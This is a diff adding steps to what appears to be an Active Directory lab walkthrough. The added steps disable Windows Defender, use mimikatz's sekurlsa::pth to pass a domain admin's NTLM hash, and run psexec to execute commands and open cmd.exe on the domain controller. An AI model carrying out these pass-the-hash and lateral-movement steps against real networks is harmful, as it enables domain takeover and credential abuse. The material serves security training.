@@ -59,3 +59,23 @@ Screenshot
 Log out and log back in as non domain user.
 
 When logged in, download and extract sysinternal pstools from https://docs.microsoft.com/en-us/sysinternals/downloads/pstools 
+
+Turn off Windows Defender
+
+We will me using mimikatz in this exploit. So, download and extract mimikatz_trunk.zip from https://github.com/gentilkiwi/mimikatz/releases
+
+Run a powershell window as admin, navigate to mimikatz, launch the exe and run the following commands:
+
+`privilege::debug`
+
+(Should be 20 OK)
+
+`sekurlsa::pth /user:{{domain_admin}} /domain:shire.local /ntlm:{{NT_HASH}}`
+
+It will open a cmd window with this command, you should now be able to run commands as domain admin on a remote server using psexec:
+
+`psexec \\dc-server-name ipconfig /all`
+
+`psexec \\shire.local cmd.exe`
+
+Screenshot
